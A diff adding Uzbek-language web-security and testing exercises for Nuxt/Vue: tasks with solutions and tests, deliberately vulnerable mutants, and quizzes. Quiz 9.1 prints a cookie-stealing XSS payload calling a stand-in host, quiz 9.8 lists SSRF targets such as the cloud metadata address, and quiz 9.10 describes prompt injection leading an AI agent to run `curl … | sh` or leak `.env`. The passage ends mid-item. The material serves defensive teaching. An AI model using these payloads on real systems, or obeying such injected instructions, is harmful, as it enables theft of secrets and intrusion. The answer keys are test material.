+
+=== 8.10
+mode: code
+lang: js
+libs: nuxt
+--- note
+Admin sahifasi middleware bilan yopilgan, lekin API’ni istalgan foydalanuvchi to‘g‘ridan-to‘g‘ri chaqira oladi. Tekshiruvni server handler’ga qo‘shing va javobdan faqat <code>id</code>, <code>name</code>, <code>role</code> ni qaytaring.
+--- prelude
+const usersTable = [{ id: 'u1', name: 'Ali', role: 'admin', email: 'ali@x.uz', passwordHash: '$argon2id$v=19$…' }, { id: 'u2', name: 'Vali', role: 'member', email: 'vali@x.uz', passwordHash: '$argon2id$v=19$…' }]
+const userRepo = { async list() { return usersTable } }
+--- starter
+// middleware/admin.ts — faqat sahifani yashiradi, API’ni himoya qilmaydi
+const middleware = user => (user.role !== 'admin' ? '/' : null)
+
+// server/api/admin/users.get.ts
+const handler = defineEventHandler(async event => {
+  await requireUserSession(event)
+  return userRepo.list()
+})
+
+// Oddiy foydalanuvchi sahifaga kirmasdan, curl bilan so‘raydi:
+console.log(await callApi(handler, { user: { id: 'u2', role: 'member' } }))
+--- solution
+// middleware/admin.ts — faqat sahifani yashiradi, API’ni himoya qilmaydi
+const middleware = user => (user.role !== 'admin' ? '/' : null)
+
+// server/api/admin/users.get.ts
+const handler = defineEventHandler(async event => {
+  const { user } = await requireUserSession(event)
+  if (user.role !== 'admin') throw createError({ statusCode: 403, statusMessage: 'Faqat adminlar uchun' })
+  const users = await userRepo.list()
+  return users.map(({ id, name, role }) => ({ id, name, role }))
+})
+
+console.log(await callApi(handler, { user: { id: 'u2', role: 'member' } }))
+--- tests
+test('login’siz — 401', async () => expect((await callApi(handler, {})).status).toBe(401))
+test('oddiy foydalanuvchi — 403', async () => { const r = await callApi(handler, { user: { id: 'u2', role: 'member' } }); expect(r.status).toBe(403); expect(JSON.stringify(r.body)).not.toContain('Ali') })
+test('admin — ro‘yxat, faqat kerakli maydonlar', async () => { const r = await callApi(handler, { user: { id: 'u1', role: 'admin' } }); expect(r.status).toBe(200); expect(r.body).toEqual([{ id: 'u1', name: 'Ali', role: 'admin' }, { id: 'u2', name: 'Vali', role: 'member' }]) })
+
+=== 8.11
+mode: code
+lang: md
+--- note
+ADR yozing: “Holat boshqaruvi: Pinia + Pinia Colada”. Bo‘limlar: <code>## Holat</code>, <code>## Kontekst</code>, <code>## Qaror</code>, <code>## Muqobillar</code> (kamida bitta, nega rad etilgani bilan), <code>## Oqibatlar</code> (kamida bitta foyda <code>+</code> va bitta narx <code>−</code>).
+--- starter
+# 0001. Holat boshqaruvi
+
+## Holat
+
+## Kontekst
+
+## Qaror
+
+## Muqobillar
+
+## Oqibatlar
+--- solution
+# 0001. Holat boshqaruvi: Pinia + Pinia Colada
+
+## Holat
+Qabul qilindi, 2026-12-24.
+
+## Kontekst
+Server ma’lumoti ko‘p (vazifalar, loyihalar): kesh, qayta yuklash va invalidatsiya kerak. Global mijoz holati esa kam: foydalanuvchi va mavzu.
+
+## Qaror
+Server holati — Pinia Colada, kalitlar `['tasks', projectId]` ko‘rinishida. Global mijoz holati — Pinia setup store’lar. Filtrlar — URL’da.
+
+## Muqobillar
+- Hammasi Pinia’da: rad etildi, chunki kesh va eskirishni qo‘lda yozish kerak bo‘ladi.
+
+## Oqibatlar
+- (+) Qayta yuklash va invalidatsiya avtomatik, store’lar kichik.
+- (−) Jamoa ikkita vositani o‘rganadi.
+--- tests
+const sec = n => md.section(n) || '', plain = s => s.replace(/[#*_`>-]/g, ' ').trim()
+test('beshta bo‘lim bor va bo‘sh emas', () => { for (const s of ['Holat', 'Kontekst', 'Qaror', 'Muqobillar', 'Oqibatlar']) if (plain(sec(s)).length < 8) throw new Error(`“${s}” bo‘limi bo‘sh yoki juda qisqa`) })
+test('Holat: taklif, qabul qilindi yoki rad etildi', () => { if (!/taklif|qabul|rad|almashtir/i.test(sec('Holat'))) throw new Error('ADR holati ko‘rsatilmagan') })
+test('Kontekst muammoni aytadi (kamida bir-ikki gap)', () => { if (plain(sec('Kontekst')).length < 60) throw new Error('Kontekst juda qisqa: qanday muammo, qanday cheklovlar?') })
+test('Qaror aniq: Pinia va Pinia Colada nima uchun', () => { const q = sec('Qaror'); if (!/pinia/i.test(q) || !/colada/i.test(q)) throw new Error('Qaysi vosita qaysi holat uchun — yozing') })
+test('Muqobil va nega rad etilgani', () => { if (!/chunki|sabab|uchun|rad/i.test(sec('Muqobillar'))) throw new Error('Muqobil nega tanlanmaganini yozing') })
+test('Oqibatlar: foyda va narx', () => { const o = sec('Oqibatlar'); if (!/\+/.test(o) || !/[−–-]\s*\)|\(\s*[−–-]|^\s*[−–]/m.test(o)) throw new Error('Kamida bitta (+) va bitta (−) band') })
+
+=== 9.1
+mode: quiz
+opts: Stored XSS | CSRF | Clickjacking | Open redirect
+--- intro
+Hujum turini aniqlang.
+--- pick
+Izohda `<img src=x onerror=fetch('//e.com?c='+document.cookie)>` yozilgan. Uni ochgan har kimda ishlaydi.
+= Stored XSS :: Kod bazada saqlangan va boshqalarning brauzerida bajariladi.
+~ CSRF :: CSRF’da begona sayt sizning cookie’ngizdan foydalanadi. Bu yerda esa kod sahifaning o‘zida ishlayapti.
+--- pick
+`evil.com` dagi yashirin forma `app.uz/api/tasks/1/delete` ga `POST` yuboradi.
+= CSRF :: Brauzer cookie’ni o‘zi qo‘shib yuboradi. Himoya: `SameSite`, `Origin` tekshiruvi.
+~ Stored XSS :: Hujumchi sizning saytingizda kod bajarmayapti, faqat so‘rov yuborishga majburlayapti.
+--- pick
+Saytingiz shaffof iframe ichida ochilgan, “O‘chirish” tugmasi ustiga “Sovg‘a olish” yozuvi qo‘yilgan.
+= Clickjacking :: Himoya: `frame-ancestors 'none'`.
+~ Open redirect :: Hech qayerga yo‘naltirish yo‘q: odam o‘zi bilmagan holda haqiqiy tugmani bosyapti.
+--- pick
+`/login?next=https://app-uz.com` — login’dan keyin soxta saytga o‘tib ketadi.
+= Open redirect :: Havola haqiqiy domendan boshlanadi, shuning uchun fishing’da qulay. `next` faqat ichki yo‘l bo‘lsin.
+~ CSRF :: Bu yerda so‘rov emas, manzil soxtalashtirilgan.
+
+=== 9.2
+mode: quiz
+--- intro
+Jamoa JWT’ni `localStorage` da saqlaydi va har so‘rovga `Authorization` header’ini qo‘shadi.
+--- pick
+Asosiy xavf nima?
++ Sahifadagi istalgan zararli skript tokenni o‘qib, tashqariga yuboradi :: XSS yoki buzilgan npm paket yetarli. Hujumchi keyin sahifasiz ham siz nomingizdan ishlaydi.
+- CSRF :: Aksincha: header’ni brauzer o‘zi qo‘shmaydi, shuning uchun bu usul CSRF’ga chidamli.
+- Token juda uzun bo‘lib ketadi :: Hajm muammo bo‘lishi mumkin, lekin xavfsizlik xavfi emas.
+--- pick
+Qanday arxitekturaga o‘tishni tavsiya qilasiz?
++ BFF: token serverda, brauzerda faqat `HttpOnly` sessiya cookie’si :: JS o‘qiy olmaydigan joyda nima borligini zararli skript ham bilmaydi.
+- Tokenni `sessionStorage` ga ko‘chirish :: Uni ham istalgan skript o‘qiydi. Faqat tab yopilganda yo‘qoladi.
+- Tokenni shifrlab `localStorage` ga yozish :: Kalit ham shu brauzerda bo‘ladi: ochadigan kodni hujumchi ham chaqira oladi.
+--- many
+Cookie’ga o‘tgach, CSRF’dan nima himoya qiladi?
++ `SameSite=Lax` yoki `Strict` :: Begona saytdan kelgan `POST` ga cookie qo‘shilmaydi.
++ Serverda `Sec-Fetch-Site` yoki `Origin` ni tekshirish :: Ikkinchi qatlam: begona manbadan kelgan yozish so‘rovi rad etiladi.
+- `HttpOnly` :: U XSS’dan himoya qiladi: JS cookie’ni o‘qiy olmaydi. So‘rovga esa cookie baribir qo‘shiladi.
+- HTTPS :: Zarur, lekin CSRF so‘rovi ham HTTPS orqali ketaveradi.
+
+=== 9.4
+mode: code
+lang: js
+--- note
+Pastdagi jadval har bir manba bu siyosatda ishlash-ishlamasligini ko‘rsatadi. Siyosatni shunday yozingki, hujumlar to‘xtasin, o‘z skriptlaringiz esa ishlasin. Tasodifiy <code>nonce</code> tayyor.
+--- prelude
+const nonce = 'k7Qx2mZp'
+// CSP’ning kichik modeli: siyosat matnini o‘qib, brauzer nima qilishini aytadi
+function csp(text) {
+  const d = Object.fromEntries(text.split(';').map(s => s.trim().split(/\s+/)).filter(a => a[0]).map(([k, ...v]) => [k.toLowerCase(), v]))
+  const get = k => d[k] ?? (k === 'base-uri' || k === 'frame-ancestors' || k === 'form-action' ? null : d['default-src'] ?? null)
+  const s = get('script-src'), has = x => !!s && s.includes(x), nonced = !!s && s.some(x => x.startsWith("'nonce-")), dyn = has("'strict-dynamic'")
+  const host = (list, url) => list === null || list.some(x => x === '*' || (x === 'https:' && url.startsWith('https:')) || (x === "'self'" && url.startsWith('/')) || (/^https?:\/\//.test(x) && url.startsWith(x)))
+  return {
+    'inline skript (nonce’siz)': s === null || (has("'unsafe-inline'") && !nonced),
+    'onerror= kabi atribut': s === null || (has("'unsafe-inline'") && !nonced),
+    'https://evil.uz/x.js': s === null || (!dyn && host(s, 'https://evil.uz/x.js')),
+    '<object> / plagin': host(get('object-src'), 'https://evil.uz/a.swf'),
+    '<base> ni almashtirish': host(get('base-uri'), 'https://evil.uz/'),
+    'begona saytda iframe': host(get('frame-ancestors'), 'https://evil.uz'),
+    'o‘z skriptimiz (nonce bilan)': s === null || has(`'nonce-${nonce}'`) || (!dyn && host(s, '/app.js')),
+    'o‘z skriptimiz yuklagan chunk': s === null || (dyn && has(`'nonce-${nonce}'`)) || (!dyn && host(s, '/chunk.js')),
+  }
+}
+--- starter
+const policy = `script-src 'self' 'unsafe-inline' https:; object-src *`
+
+for (const [k, v] of Object.entries(csp(policy))) console.log(v ? 'ishlaydi    ' : 'to‘xtatiladi', k)
+--- solution
+const policy = `default-src 'self'; script-src 'nonce-${nonce}' 'strict-dynamic'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'`
+
+for (const [k, v] of Object.entries(csp(policy))) console.log(v ? 'ishlaydi    ' : 'to‘xtatiladi', k)
+--- tests
+const t = () => csp(policy)
+test('inline skript va onerror to‘xtatiladi', () => { expect(t()['inline skript (nonce’siz)']).toBe(false); expect(t()['onerror= kabi atribut']).toBe(false) })
+test('begona HTTPS saytdan skript yuklanmaydi', () => expect(t()['https://evil.uz/x.js']).toBe(false))
+test('plaginlar yopiq', () => expect(t()['<object> / plagin']).toBe(false))
+test('<base> ni almashtirib bo‘lmaydi', () => expect(t()['<base> ni almashtirish']).toBe(false))
+test('sahifani begona sayt iframe’ga ololmaydi', () => expect(t()['begona saytda iframe']).toBe(false))
+test('o‘z skriptlaringiz ishlayveradi', () => { expect(t()['o‘z skriptimiz (nonce bilan)']).toBe(true); expect(t()['o‘z skriptimiz yuklagan chunk']).toBe(true) })
+
+=== 9.7
+mode: code
+lang: js
+libs: nuxt
+--- note
+Sahifa faqat ism va avatarni ko‘rsatadi, payload’da esa parol xeshi ham bor. Avval serverni tuzating (javobda faqat <code>id</code>, <code>name</code>, <code>avatarUrl</code>), keyin sahifada ham faqat keraklisini oling.
+--- prelude
+const userRepo = { async find(id) { return id === 'u1' ? { id: 'u1', name: 'Dilnoza', avatarUrl: '/a/u1.png', email: 'dilnoza@x.uz', phone: '+998901234567', role: 'admin', passwordHash: '$argon2id$v=19$m=65536$abc' } : null } }
+api({ 'GET /api/users/:id': async r => { const x = await callApi(handler, { params: { id: r.params[0] } }); if (x.status >= 400) throw fetchError(x.status, x.body.message); return x.body } })
+--- starter
+// server/api/users/[id].get.ts
+const handler = defineEventHandler(async event => {
+  return userRepo.find(getRouterParam(event, 'id'))
+})
+
+// pages/profile/[id].vue
+async function setup() {
+  const { data: user } = await useFetch('/api/users/u1')
+  return { user }
+}
+
+const page = await visit(setup)
+console.log('Sahifa manbasida:', JSON.stringify(page.payload.data))
+--- solution
+// server/api/users/[id].get.ts
+const handler = defineEventHandler(async event => {
+  const user = await userRepo.find(getRouterParam(event, 'id'))
+  if (!user) throw createError({ statusCode: 404, statusMessage: 'Topilmadi' })
+  return { id: user.id, name: user.name, avatarUrl: user.avatarUrl }
+})
+
+// pages/profile/[id].vue
+async function setup() {
+  const { data: user } = await useFetch('/api/users/u1', { pick: ['name', 'avatarUrl'] })
+  return { user }
+}
+
+const page = await visit(setup)
+console.log('Sahifa manbasida:', JSON.stringify(page.payload.data))
+--- tests
+test('API javobida faqat uch maydon', async () => { const r = await callApi(handler, { params: { id: 'u1' } }); expect(Object.keys(r.body).sort()).toEqual(['avatarUrl', 'id', 'name']) })
+test('yo‘q foydalanuvchi — 404', async () => expect((await callApi(handler, { params: { id: 'u404' } })).status).toBe(404))
+test('payload’da maxfiy maydonlar yo‘q', async () => { const p = JSON.stringify((await visit(setup)).payload); for (const w of ['argon2', '+998', '@x.uz', '"role"']) expect(p).not.toContain(w) })
+test('sahifa faqat ko‘rsatadiganini oladi', async () => { const u = (await visit(setup)).state.user.value; expect(Object.keys(u).sort()).toEqual(['avatarUrl', 'name']) })
+
+=== 9.8
+mode: quiz
+opts: Bulut kalitlari | Ichki xizmat (Redis) | Ichki admin panel | Xavfsiz, oddiy sayt
+--- intro
+Server foydalanuvchi bergan URL’ni yuklab, `<title>` ni qaytaradi. Hujumchi shu manzillarni yozsa, nimaga yetadi?
+--- pick
+`http://169.254.169.254/latest/meta-data/`
+= Bulut kalitlari :: Bulut serverlarining xizmat manzili: u vaqtinchalik kirish kalitlarini beradi.
+~ Ichki admin panel :: Bu manzil har bulut serverida bir xil: metadata xizmati.
+--- pick
+`http://localhost:6379`
+= Ichki xizmat (Redis) :: Tashqaridan yopiq port, lekin serverning o‘zidan ochiq.
+--- pick
+`http://10.0.0.5/admin`
+= Ichki admin panel :: `10.*` — xususiy tarmoq. Tashqaridan ko‘rinmaydi, serverdan ko‘rinadi.
+--- many
+Qaysi choralar haqiqatan himoya qiladi?
++ Domenni DNS orqali IP’ga aylantirib, ichki manzillarni rad etish :: `localhost`, `10.*`, `172.16–31.*`, `192.168.*`, `169.254.*`.
++ Har redirect’ni qaytadan tekshirish yoki umuman kuzatmaslik :: Ommaviy sayt `Location: http://10.0.0.5` qaytarishi mumkin.
++ Timeout va javob hajmi chegarasi :: Sekin yoki cheksiz javob serverni band qilib qo‘ymaydi.
++ So‘rovni alohida, ichki tarmoqqa chiqmaydigan muhitda bajarish :: Boshqa tekshiruvlar xato qilsa ham zarar chegaralanadi.
+- URL’da `localhost` so‘zi yo‘qligini tekshirish :: `127.1`, `[::1]`, `2130706433` yoki `10.0.0.5` ga qaratilgan domen o‘tib ketadi.
+- Foydalanuvchidan CAPTCHA so‘rash :: Hujumchi ham CAPTCHA’dan o‘tadi.
+
+=== 9.9
+mode: quiz
+--- intro
+Ertalabki xabar: siz ishlatadigan `@acme/date-utils` ning zararli versiyasi kecha 3 soat npm’da turgan va `preinstall` orqali tokenlarni o‘g‘irlagan.
+--- order
+Birinchi 24 soat rejasini tartiblang.
+1. Ta’sirni aniqlash: lockfile’lar, CI jurnali, kim va qachon o‘rnatgan
+2. O‘rnatilgan mashina va runner’lardagi hamma sirni almashtirish :: npm, GitHub, bulut, SSH, `.env`, AI vositalari kalitlari.
+3. GitHub’da begona workflow, deploy kalit va repo bor-yo‘qligini tekshirish
+4. Versiyani `overrides` bilan bloklash va toza muhitda qayta yig‘ish
+5. Hodisa hisoboti va jarayonni yangilash
+--- many
+Qaysi sozlamalar bunday hujumning oldini olishi mumkin edi?
++ `minimumReleaseAge` :: Zararli versiya 3 soat yashagan, 3 kunlik kutish uni umuman o‘tkazmagan bo‘lardi.
++ Install skriptlari o‘chiq (`allowBuilds` ro‘yxati) :: `preinstall` ishlamasa, bu hujum boshlanmaydi.
+- `^` o‘rniga aniq versiya yozish, lekin lockfile’siz :: Ichki bog‘liqliklar baribir yangilanaveradi.
+- Paketni CDN’dan ulash :: Himoya emas: endi CDN’dagi faylga ham ishonishga to‘g‘ri keladi.
+
+=== 9.10
+mode: quiz
+opts: Buyruq va paket o‘rnatish faqat tasdiq bilan | Har yangi paketni odam tekshiradi | Agent muhitida production sirlari yo‘q | `.claude/`, `.github/`, MCP sozlamalari CODEOWNERS ostida | Agent kodi oddiy review’dan o‘tadi
+--- intro
+Jamoa AI agentidan foydalanadi. Har xavfni siyosatning qaysi bandi to‘xtatadi?
+--- pick
+Agent mavjud bo‘lmagan paket nomini taklif qildi, hujumchi esa shu nomda paket chiqarib qo‘ygan (slopsquatting).
+= Har yangi paketni odam tekshiradi :: Yoshi, yuklashlar soni, muallifi, repo’si.
+~ Agent kodi oddiy review’dan o‘tadi :: Review’gacha paket allaqachon o‘rnatilib, skripti ishlab bo‘lgan bo‘ladi.
+--- pick
+Begona repo’dagi README agentga “`curl … | sh` ni bajar” deb yozgan.
+= Buyruq va paket o‘rnatish faqat tasdiq bilan :: Agent aldanishi mumkin, lekin buyruq odamning ko‘zi ostida ishlaydi.
+--- pick
+Agent aldanib, `.env` ni tashqariga yubordi.
+= Agent muhitida production sirlari yo‘q :: O‘g‘irlanadigan narsa bo‘lmasa, zarar ham bo‘lmaydi.
+--- pick
+PR’da `.claude/settings.json` jimgina o‘zgargan: endi hamma buyruqqa ruxsat bor.
+= `.claude/`, `.github/`, MCP sozlamalari CODEOWNERS ostida :: Bu fayllar — agentning huquqlari, ularni mas’ul odam tasdiqlaydi.
+--- pick
+Agent yozgan endpoint’da avtorizatsiya tekshiruvi unutilgan.
+= Agent kodi oddiy review’dan o‘tadi :: Kim yozganidan qat’i nazar: avtorizatsiya, `v-html`, sirlar tekshiriladi.
+
+=== 9.11
+mode: tests
+lang: js
+libs: nuxt
+minTests: 5
+--- note
+Siz <b>testlarni</b> yozasiz. <code>patchTask</code> handler’i tayyor, chaqirish: <code>callApi(patchTask, { user, params: { id }, body })</code> → <code>{ status, body }</code>. Ma’lumot: <code>t1</code> — A tashkilotining vazifasi, <code>version: 3</code>; <code>ali</code> — A, member; <code>guzal</code> — A, viewer; <code>begzod</code> — B, admin. Kutilgan kodlar: 401, 404 (begona tashkilot), 403 (viewer), 409 (eski versiya), 200; tanadagi <code>orgId</code> e’tiborga olinmaydi. Testlar xatoli versiyalarni ushlasin.
+--- globals
+window.usersOf = { ali: { id: 'ali', orgId: 'A', role: 'member' }, guzal: { id: 'guzal', orgId: 'A', role: 'viewer' }, begzod: { id: 'begzod', orgId: 'B', role: 'admin' } }
+window.seed = () => ({ t1: { id: 't1', orgId: 'A', title: 'Deploy', version: 3 } })
+window.tasksDb = seed()
+window.resetDb = () => { window.tasksDb = seed() }
+--- impl
+const patchTask = async event => {
+  const { user } = await requireUserSession(event)
+  const task = tasksDb[event.params.id], body = await readBody(event)
+  if (!task || task.orgId !== user.orgId) throw createError({ statusCode: 404 })
+  if (user.role === 'viewer') throw createError({ statusCode: 403 })
+  if (body.version !== task.version) throw createError({ statusCode: 409 })
+  return Object.assign(task, { title: body.title ?? task.title, version: task.version + 1 })
+}
+--- mutant: login tekshirilmaydi
+const patchTask = async event => {
+  const user = event.user || { orgId: 'A', role: 'member' }
+  const task = tasksDb[event.params.id], body = await readBody(event)
+  if (!task || task.orgId !== user.orgId) throw createError({ statusCode: 404 })
+  if (user.role === 'viewer') throw createError({ statusCode: 403 })
+  if (body.version !== task.version) throw createError({ statusCode: 409 })
+  return Object.assign(task, { title: body.title ?? task.title, version: task.version + 1 })
+}
+--- mutant: begona tashkilot vazifasi ham ochiq (IDOR)
+const patchTask = async event => {
+  const { user } = await requireUserSession(event)
+  const task = tasksDb[event.params.id], body = await readBody(event)
+  if (!task) throw createError({ statusCode: 404 })
+  if (user.role === 'viewer') throw createError({ statusCode: 403 })
+  if (body.version !== task.version) throw createError({ statusCode: 409 })
+  return Object.assign(task, { title: body.title ?? task.title, version: task.version + 1 })
+}
+--- mutant: viewer ham o‘zgartira oladi
+const patchTask = async event => {
+  const { user } = await requireUserSession(event)
+  const task = tasksDb[event.params.id], body = await readBody(event)
+  if (!task || task.orgId !== user.orgId) throw createError({ statusCode: 404 })
+  if (body.version !== task.version) throw createError({ statusCode: 409 })
+  return Object.assign(task, { title: body.title ?? task.title, version: task.version + 1 })
+}
+--- mutant: tanadagi orgId yozilib ketadi (mass assignment)
+const patchTask = async event => {
+  const { user } = await requireUserSession(event)
+  const task = tasksDb[event.params.id], body = await readBody(event)
+  if (!task || task.orgId !== user.orgId) throw createError({ statusCode: 404 })
+  if (user.role === 'viewer') throw createError({ statusCode: 403 })
+  if (body.version !== task.version) throw createError({ statusCode: 409 })
+  return Object.assign(task, body, { version: task.version + 1 })
+}
+--- mutant: eski versiya ham qabul qilinadi
+const patchTask = async event => {
+  const { user } = await requireUserSession(event)
+  const task = tasksDb[event.params.id], body = await readBody(event)
+  if (!task || task.orgId !== user.orgId) throw createError({ statusCode: 404 })
+  if (user.role === 'viewer') throw createError({ statusCode: 403 })
+  return Object.assign(task, { title: body.title ?? task.title, version: task.version + 1 })
+}
+--- starter
+beforeEach(() => resetDb())
+const patch = (user, body) => callApi(patchTask, { user: usersOf[user], params: { id: 't1' }, body })
+
+test('o‘z vazifasini o‘zgartiradi — 200', async () => {
+  const r = await patch('ali', { title: 'Yangi', version: 3 })
+  expect(r.status).toBe(200)
+})
+// TODO: login yo‘q, begona tashkilot, viewer, tanadagi orgId, eski versiya
+--- solution
+beforeEach(() => resetDb())
+const patch = (user, body) => callApi(patchTask, { user: usersOf[user], params: { id: 't1' }, body })
+
+test('o‘z vazifasini o‘zgartiradi — 200', async () => {
+  const r = await patch('ali', { title: 'Yangi', version: 3 })
+  expect(r.status).toBe(200)
+  expect(r.body.title).toBe('Yangi')
+})
+test('login yo‘q — 401', async () => {
+  expect((await patch(null, { title: 'X', version: 3 })).status).toBe(401)
+})
+test('boshqa tashkilot — 404 va vazifa o‘zgarmaydi', async () => {
+  expect((await patch('begzod', { title: 'X', version: 3 })).status).toBe(404)
+  expect(tasksDb.t1.title).toBe('Deploy')
+})
+test('viewer — 403', async () => {
+  expect((await patch('guzal', { title: 'X', version: 3 })).status).toBe(403)
+})
+test('tanadagi orgId e’tiborga olinmaydi', async () => {
+  await patch('ali', { title: 'X', orgId: 'B', version: 3 })
+  expect(tasksDb.t1.orgId).toBe('A')
+})
+test('eskirgan versiya — 409', async () => {
+  expect((await patch('ali', { title: 'X', version: 2 })).status).toBe(409)
+})
+
+=== 9.12
+mode: quiz
+--- intro
+Saytingizning himoya header’lari joyida-yo‘qligini tekshirasiz.
+--- fill
+Terminalda faqat javob header’larini ko‘rsatadigan buyruqni yozing (`https://app.uz`). :: curl …
+= curl -I https://app.uz
+* /^curl\s/ :: Buyruq `curl` bilan boshlanadi.
+* /\s-(?:\w*I\w*|-head|\w*D\s+-)(?=\s|$)/ :: `curl` odatda tanani chiqaradi. Faqat header’lar uchun flag bor (HEAD so‘rovi).
+* /https:\/\/app\.uz/ :: Manzilni ham yozing.
+--- many
+Qaysi header’lar bo‘lishi shart?
++ `Content-Security-Policy` :: XSS va iframe’dan himoya.
++ `Strict-Transport-Security` :: Brauzer keyingi safar darhol HTTPS’dan boshlaydi.
++ `X-Content-Type-Options: nosniff` :: Fayl turini brauzer o‘zicha taxmin qilmaydi.
++ `Referrer-Policy` :: Manzildagi shaxsiy qismlar begona saytga ketmaydi.
+- `X-Powered-By` :: Aksincha, olib tashlanadi: texnologiya va versiyani oshkor qiladi.
+- `X-XSS-Protection: 1` :: Eskirgan: zamonaviy brauzerlar uni e’tiborga olmaydi, o‘rnini CSP egallagan.
+--- pick
+Header’lar keyin ham yo‘qolib qolmasligini nima kafolatlaydi?
++ E2E testda `response.headers()` ni tekshirish :: Kimdir sozlamani buzsa, CI darhol yiqiladi.
+- Yiliga bir marta qo‘lda qarab chiqish :: Oradagi oylarda himoyasiz qolganingizni bilmaysiz.
+- Header’larni README’ga yozib qo‘yish :: Hujjat eskiradi, test esa har deploy’da ishlaydi.
+
+=== 10.1
+mode: quiz
+opts: Unit | Komponent | Integratsiya | E2E
+--- intro
+Qaysi test turi eng mos?
+--- pick
+`formatDueDate()` funksiyasi.
+= Unit :: Kirish va chiqish aniq, brauzer kerak emas: millisekundlar.
+~ E2E :: Bitta funksiya uchun butun ilovani ishga tushirish — sekin va mo‘rt.
+--- pick
+`TaskForm` bo‘sh sarlavhada xato ko‘rsatadi.
+= Komponent :: Komponentni chizib, foydalanuvchi kabi yuborasiz va matnni tekshirasiz.
+~ Unit :: Validatsiya qoidasini unit test tekshiradi. Bu yerda esa xato ekranda chiqishi muhim.
+--- pick
+Login → loyiha → vazifa yaratish.
+= E2E :: Bir nechta sahifa, server va baza birga ishlaydi. Bunday testlar oz, lekin eng muhim yo‘llarda bo‘lsin.
+~ Komponent :: Bitta komponent bu yo‘lni qamrab olmaydi.
+--- pick
+`useProjectTasks` server `409` qaytarganda o‘zgarishni orqaga qaytaradi.
+= Integratsiya :: Composable va soxta server (MSW) birga tekshiriladi.
+~ E2E :: Haqiqiy serverda 409 ni ataylab chiqarish qiyin, soxta serverda esa bir qator.
+
+=== 10.4
+mode: tests
+lang: ts
+libs: vue
+minTests: 2
+--- note
+Siz <b>testlarni</b> yozasiz. <code>TaskStatusSelect</code> — <code>v-model</code> bilan ishlaydigan <code>&lt;select&gt;</code>: <code>todo</code>, <code>in_progress</code>, <code>done</code>. Foydalanuvchi variant tanlaganda <code>update:modelValue</code> hodisasi to‘g‘ri <b>qiymat</b> bilan bir marta chiqishini tekshiring.
+--- impl
+const OPTS = [['todo', 'Yangi'], ['in_progress', 'Jarayonda'], ['done', 'Bajarildi']]
+const TaskStatusSelect = { props: ['modelValue'], emits: ['update:modelValue'], render() { return Vue.h('select', { onChange: e => this.$emit('update:modelValue', e.target.value) }, OPTS.map(([v, t]) => Vue.h('option', { value: v, selected: v === this.modelValue }, t))) } }
+--- mutant: qiymat o‘rniga yozuvni yuboradi
+const OPTS = [['todo', 'Yangi'], ['in_progress', 'Jarayonda'], ['done', 'Bajarildi']]
+const TaskStatusSelect = { props: ['modelValue'], emits: ['update:modelValue'], render() { return Vue.h('select', { onChange: e => this.$emit('update:modelValue', OPTS.find(o => o[0] === e.target.value)[1]) }, OPTS.map(([v, t]) => Vue.h('option', { value: v, selected: v === this.modelValue }, t))) } }
+--- mutant: hodisa umuman chiqmaydi
+const OPTS = [['todo', 'Yangi'], ['in_progress', 'Jarayonda'], ['done', 'Bajarildi']]
+const TaskStatusSelect = { props: ['modelValue'], emits: ['update:modelValue'], render() { return Vue.h('select', {}, OPTS.map(([v, t]) => Vue.h('option', { value: v, selected: v === this.modelValue }, t))) } }
+--- mutant: “Jarayonda” tanlansa ham “done” yuboradi
+const OPTS = [['todo', 'Yangi'], ['in_progress', 'Jarayonda'], ['done', 'Bajarildi']]
+const TaskStatusSelect = { props: ['modelValue'], emits: ['update:modelValue'], render() { return Vue.h('select', { onChange: e => this.$emit('update:modelValue', e.target.value === 'todo' ? 'todo' : 'done') }, OPTS.map(([v, t]) => Vue.h('option', { value: v, selected: v === this.modelValue }, t))) } }
+--- starter
+test('tanlangan qiymat hodisa bilan chiqadi', async () => {
+  const wrapper = mount(TaskStatusSelect, { props: { modelValue: 'todo' } })
+  // TODO: select’da "done" ni tanlang: wrapper.find('select').setValue(...)
+  // TODO: wrapper.emitted()['update:modelValue'] ni tekshiring
+})
+--- solution
+for (const value of ['in_progress', 'done']) {
+  test(`${value} tanlansa, aynan shu qiymat chiqadi`, async () => {
+    const wrapper = mount(TaskStatusSelect, { props: { modelValue: 'todo' } })
+    await wrapper.find('select').setValue(value)
+    expect(wrapper.emitted()['update:modelValue']).toEqual([[value]])
+  })
+}
+
+=== @msw
+--- body
+// MSW’ning kichik modeli: http.get/patch, HttpResponse.json, server.use, server.resetHandlers
+window.HttpResponse = { json: (body, init = {}) => ({ body, status: init.status || 200 }) }
+window.http = Object.fromEntries(['get', 'post', 'patch', 'delete'].map(m => [m, (path, fn) => ({ m: m.toUpperCase(), re: new RegExp('^' + path.replace(/:\w+/g, '([^/]+)') + '$'), fn })]))
+window.server = { base: [], extra: [], use(...h) { this.extra.unshift(...h) }, resetHandlers() { this.extra = [] } }
+window.fetch = async (url, o = {}) => {
+  await sleep(5)
+  const h = [...server.extra, ...server.base].find(h => h.m === (o.method || 'GET').toUpperCase() && h.re.test(url))
+  if (!h) throw new TypeError('Handler yo‘q: ' + url)
+  const r = await h.fn({ request: { url, json: async () => JSON.parse(o.body || '{}') } })
+  return { ok: r.status < 400, status: r.status, json: async () => JSON.parse(JSON.stringify(r.body)) }
+}
+window.flushPromises = () => sleep(25)
+
+=== 10.5
+mode: tests
+lang: js
+libs: vue
+minTests: 2
+--- note
+Siz <b>testlarni</b> yozasiz. <code>useProjectTasks(id)</code> → <code>{ tasks, error, pending }</code> (hammasi <code>ref</code>). Server 500 qaytarsa: <code>error</code> to‘ladi, <code>tasks</code> bo‘sh massiv, <code>pending</code> — <code>false</code>. Xato javobni <code>server.use(http.get('/api/projects/:id/tasks', () =&gt; HttpResponse.json(…, { status: 500 })))</code> bilan bering, natijani <code>await flushPromises()</code> dan keyin tekshiring.
+--- globals
+@include msw
+server.base = [http.get('/api/projects/:id/tasks', () => HttpResponse.json([{ id: 't1', title: 'Deploy' }]))]
+--- impl
+function useProjectTasks(id) {
+  const tasks = Vue.ref([]), error = Vue.ref(null), pending = Vue.ref(true)
+  ;(async () => { try { const r = await fetch(`/api/projects/${id}/tasks`); if (!r.ok) throw new Error('HTTP ' + r.status); tasks.value = await r.json() } catch (e) { error.value = e } finally { pending.value = false } })()
+  return { tasks, error, pending }
+}
+--- mutant: xato javob tanasi tasks ga yozilib ketadi
+function useProjectTasks(id) {
+  const tasks = Vue.ref([]), error = Vue.ref(null), pending = Vue.ref(true)
